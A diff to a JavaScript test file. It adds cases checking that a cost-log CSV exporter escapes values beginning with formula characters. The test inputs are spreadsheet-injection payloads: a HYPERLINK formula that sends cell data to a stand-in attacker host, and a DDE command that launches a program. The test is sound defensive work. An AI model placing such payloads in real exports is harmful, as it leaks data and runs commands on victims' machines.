@@ -365,4 +365,23 @@ describe("buildCostLogsCsv", () => {
     const csv = buildCostLogsCsv([]);
     expect(csv.split("\r\n")).toHaveLength(1);
   });
+
+  it.each([
+    ['=HYPERLINK("https://attacker.test?d="&A2,"x")'],
+    ["+1+cmd|' /C calc'!A0"],
+    ["-2+3"],
+    ["@SUM(A1:A9)"],
+    ["\t=1+1"],
+    ["\r=1+1"],
+    ["  =1+1"],
+    ["\u0000=1+1"],
+  ])("makes a model name %j read as text, not a formula", (model) => {
+    const csv = buildCostLogsCsv([
+      makeLog({ model, block_name: "=cmd", email: "@evil" }),
+    ]);
+    const row = csv.split("\r\n")[1];
+    expect(row).toContain(`"'${model.replace(/"/g, '""')}"`);
+    expect(row).toContain(`"'=cmd"`);
+    expect(row).toContain(`"'@evil"`);
+  });
 });
